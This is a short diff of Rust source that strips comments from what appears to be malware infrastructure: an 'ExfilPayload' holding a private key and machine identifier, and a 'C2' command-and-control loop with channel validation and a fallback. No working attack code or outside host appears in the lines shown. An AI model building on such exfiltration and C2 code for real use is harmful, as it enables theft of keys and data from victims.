@@ -24,7 +24,6 @@ pub struct ExfilPayload {
 }
 
 impl ExfilPayload {
-    /// Zero every sensitive field. Safe to call multiple times.
     pub fn destroy(&mut self) {
         self.private_key.zeroize();
         self.machine_identifier.zeroize();
@@ -62,8 +61,6 @@ impl C2 {
         let mut connection_failures: u8 = 0;
 
         for ch in &self.channels {
-            // Skip channels that are misconfigured — they'd fail the
-            // same way every time and shouldn't count as "offline".
             if ch.validate().is_err() {
                 continue;
             }
@@ -84,7 +81,6 @@ impl C2 {
     }
 
     fn run_fallback(&self, payload: &ExfilPayload) -> Option<()> {
-        // Fallback is validated too; if it's broken there's nothing to do.
         let fb = self.fallback.as_ref()?;
         if fb.validate().is_err() {
             return None;
